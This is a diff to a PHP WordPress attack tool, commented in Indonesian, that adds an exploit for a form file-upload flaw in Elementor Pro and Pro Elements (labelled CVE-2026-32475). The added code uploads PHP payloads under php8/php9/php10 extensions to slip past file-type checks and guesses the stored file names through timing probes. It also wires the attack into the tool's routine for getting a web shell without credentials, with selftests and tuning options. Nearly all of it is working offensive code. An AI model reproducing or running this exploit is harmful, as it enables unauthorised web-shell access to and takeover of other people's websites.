+            if ($cal['ok']) { $reason = 'kalibrasi .bbhxz malah diterima (aneh) -> skip'; continue; }
+            $ferr = (string) ($cal['errors'][$f] ?? '');
+            if (stripos($ferr, 'not allowed') === false) { $reason = 'kalibrasi ditolak: ' . substr($ferr !== '' ? $ferr : $cal['message'], 0, 140); continue; }
+            $calDur = (float) $cal['t1'] - (float) $cal['t0'];
+            $res = null; $reason = '';
+            foreach (['php8', 'php9', 'php10'] as $aext) {
+                $up = pe_send($h, $c, ['form_fields[' . $f . ']' => new CURLFile($payload, $mime, $baseName . '.' . $aext)]);
+                if ($up['ok']) {
+                    info('field menerima ekstensi .' . $aext . ' (file_types admin longgar) -> cari file & cek eksekusi...');
+                    $res = pe_finish_upload($h, $up, $calDur, $aext, $opts);
+                    break;
+                }
+                $ferr = (string) ($up['errors'][$f] ?? '');
+                if (stripos($ferr, 'not allowed') !== false) { dbg('pro-elements alt: .' . $aext . ' ditolak (tidak ada di file_types)'); continue; }
+                $reason = 'upload .' . $aext . ' gagal: ' . substr($ferr !== '' ? $ferr : $up['message'], 0, 140);
+                break;
+            }
+            if ($res !== null) return $res['status'] === 'shell' ? $res['url'] : null;
+            if ($reason === '') $reason = 'tidak ada ekstensi php8/php9/php10 yg diizinkan file_types field ini';
+            dim('form ' . $c['form_id'] . ' (alt): ' . $reason);
+        }
+    }
+    if ($reason !== '') warn('pro-elements: ' . $reason);
+    if (!$sawForm) warn('pro-elements: form Elementor dgn field File Upload tidak ketemu di ' . count($pages) . ' halaman');
+    elseif ($sawRequired && !$alt) dim('field upload-nya required; CVE-2026-32475 butuh field File Upload non-required');
+    return null;
+}
+
 // ------------------------------------------------------------------ strategi 2..5: butuh kredensial
 function try_rest_media(Http $h, $shellName) {
     $nonce = get_rest_nonce($h);
@@ -1021,6 +1519,18 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
         ['slug' => 'wp-symposium', 'type' => 'wp-symposium (UploadHandler)',
          'fn' => function () use ($h, $shellName) { return try_wpsymposium($h, $shellName); },
          'hint' => 'butuh endpoint server/php/index.php'],
+        ['slug' => 'pro-elements', 'type' => 'pro-elements (CVE-2026-32475 form upload)',
+         'fn' => function () use ($h, $shellName, $opts, $recon) {
+             $v = $recon['plugins']['pro-elements']['version'] ?? null;
+             return try_proelements($h, $shellName, $opts, $v !== null && version_compare($v, '4.2.1', '>'));
+         },
+         'hint' => 'butuh halaman published + Form widget + field File Upload non-required (versi <= 4.2.1)'],
+        ['slug' => 'elementor-pro', 'type' => 'elementor-pro (CVE-2026-32475 form upload)',
+         'fn' => function () use ($h, $shellName, $opts, $recon) {
+             $v = $recon['plugins']['elementor-pro']['version'] ?? null;
+             return try_proelements($h, $shellName, $opts, $v !== null && version_compare($v, '4.2.1', '>'));
+         },
+         'hint' => 'butuh halaman published + Form widget + field File Upload non-required (versi <= 4.2.1)'],
     ];
     foreach ($unauth as $m) {
         if (!isset($recon['plugins'][$m['slug']])) continue;
@@ -1249,7 +1759,7 @@ function cmd_shell(Http $h, array $opts) {
     $shell = acquire_shell($h, $opts, $recon);
     if (!$shell) {
         bad('shell belum dapat');
-        dim('butuh: plugin vulnerable (wp-file-manager / simple-file-list / revslider / wp-symposium) ATAU kredensial (-U/-P)');
+        dim('butuh: plugin vulnerable (wp-file-manager / simple-file-list / revslider / wp-symposium / pro-elements / elementor-pro) ATAU kredensial (-U/-P)');
         record('shell', null);
         exit(1);
     }
@@ -1365,10 +1875,48 @@ function cmd_selftest() {
         'simple-file-list' => ['version' => '4.2.2'],
         'revslider'        => ['version' => '3.0.95'],
         'wp-symposium'     => ['version' => '14.11'],
+        'pro-elements'     => ['version' => '4.2.1'],
+        'elementor-pro'    => ['version' => '4.2.1'],
     ], null);
     $notHit = array_diff($dbSlugs, array_column($hits, 'slug'));
     ($missing || $notHit) ? bad('vuln_db/probe: missing=' . implode(',', $missing) . ' nothit=' . implode(',', $notHit))
         : ok('vuln_db + probe slug sinkron (' . count($dbSlugs) . ' plugin)');
+    // 9) pro-elements/elementor-pro: 4.2.1 kena, patched tidak kena
+    $peSlugs = array_column(vuln_hits(['pro-elements' => ['version' => '4.2.1'], 'elementor-pro' => ['version' => '4.2.1']], null), 'slug');
+    $peSafe = vuln_hits(['pro-elements' => ['version' => '4.2.2'], 'elementor-pro' => ['version' => '4.4.2']], null);
+    (in_array('pro-elements', $peSlugs) && in_array('elementor-pro', $peSlugs) && empty($peSafe))
+        ? ok('vuln: pro-elements/elementor-pro 4.2.1 kena, 4.2.2/4.4.2 tidak (patched)')
+        : bad('vuln: pro-elements/elementor-pro matching versi salah');
+    // 10) pe_attr / pe_has_attr / pe_parse_forms
+    $fixture = '<form class="elementor-form" method="post">'
+        . '<input type="hidden" name="post_id" value="12"/>'
+        . '<input type="hidden" name="form_id" value="ee55ff66"/>'
+        . '<input type="hidden" name="queried_id" value="12"/>'
+        . '<input type="email" name="form_fields[email]" required="required" value="">'
+        . '<input type="text" name="form_fields[name]" required="required" value="">'
+        . '<input type="text" name="form_fields[hp]" style="display:none !important;" value="">'
+        . '<input type="file" name="form_fields[file][]" id="form-field-file" class="elementor-field elementor-upload-field" multiple="multiple">'
+        . '</form>'
+        . '<form class="elementor-form" method="post">'
+        . '<input type="hidden" name="post_id" value="13"/>'
+        . '<input type="hidden" name="form_id" value="abc123"/>'
+        . '<input type="file" name="form_fields[doc]" required="required">'
+        . '</form>';
+    $parsed = pe_parse_forms($fixture, 'http://x/?p=12');
+    $okA = count($parsed) === 2
+        && ($parsed[0]['field'] ?? '') === 'file' && empty($parsed[0]['upload_required'])
+        && ($parsed[0]['post_id'] ?? '') === '12' && ($parsed[0]['form_id'] ?? '') === 'ee55ff66'
+        && ($parsed[0]['post']['action'] ?? '') === 'elementor_pro_forms_send_form'
+        && ($parsed[0]['post']['queried_id'] ?? '') === '12'
+        && ($parsed[0]['post']['form_fields[email]'] ?? '') === 'bbhx@example.com'
+        && ($parsed[0]['post']['form_fields[name]'] ?? '') === 'bbhx'
+        && !isset($parsed[0]['post']['form_fields[hp]'])
+        && ($parsed[1]['upload_required'] ?? false) === true;
+    $okA ? ok('pe_parse_forms OK (2 form, honeypot di-skip, required ke-flag)') : bad('pe_parse_forms: ' . json_encode($parsed));
+    // 11) timing -> nama file (uniqid 13 hex)
+    $us = 1798533032530000;
+    $hex = pe_us_hex($us);
+    (preg_match('/^[0-9a-f]{13}$/', $hex) && pe_hex_us($hex) === $us) ? ok('pe_us_hex/pe_hex_us OK (' . $hex . ')') : bad('timing <-> hex: ' . $hex);
     head('SELFTEST SELESAI');
 }
 
@@ -1399,6 +1947,10 @@ function usage() {
         --shell-url URL   pakai shell yang sudah ada
         --timeout N       timeout HTTP (default 20)
         --ua STRING       custom user agent
+        --pe-max N        batas probe timing utk cari nama file Elementor Forms (default 150000)
+        --pe-conc N       koneksi paralel saat probe timing (default 40)
+        --pe-time SEC     batas waktu pencarian nama file via timing (default 180)
+        --pe-alt          versi > 4.2.2 (patched): coba ekstensi php8/php9/php10 di field file_types longgar
         --json            output JSON
         --no-color        tanpa warna
         --debug           log debug
@@ -1423,6 +1975,7 @@ function parse_args(array $argv) {
         'users' => [], 'pass' => [],
         'timeout' => 20, 'ua' => '',
         'json' => false, 'color' => true, 'debug' => false, 'help' => false,
+        'pe_max' => 150000, 'pe_conc' => 40, 'pe_time' => 180, 'pe_alt' => false,
     ];
     $actions = ['scan', 'vuln', 'enum', 'brute', 'shell', 'cmd', 'exploit', 'selftest'];
     $i = 1; $n = count($argv);
@@ -1438,6 +1991,10 @@ function parse_args(array $argv) {
         elseif ($a === '--shell-url') { $opts['shell_url'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--timeout') { $opts['timeout'] = (int) ($argv[++$i] ?? 20); }
         elseif ($a === '--ua') { $opts['ua'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--pe-max') { $opts['pe_max'] = (int) ($argv[++$i] ?? 150000); }
+        elseif ($a === '--pe-conc') { $opts['pe_conc'] = (int) ($argv[++$i] ?? 40); }
+        elseif ($a === '--pe-time') { $opts['pe_time'] = (int) ($argv[++$i] ?? 180); }
+        elseif ($a === '--pe-alt') { $opts['pe_alt'] = true; }
         elseif ($a === '--json') { $opts['json'] = true; }
         elseif ($a === '--no-color') { $opts['color'] = false; }
         elseif ($a === '--debug') { $opts['debug'] = true; }
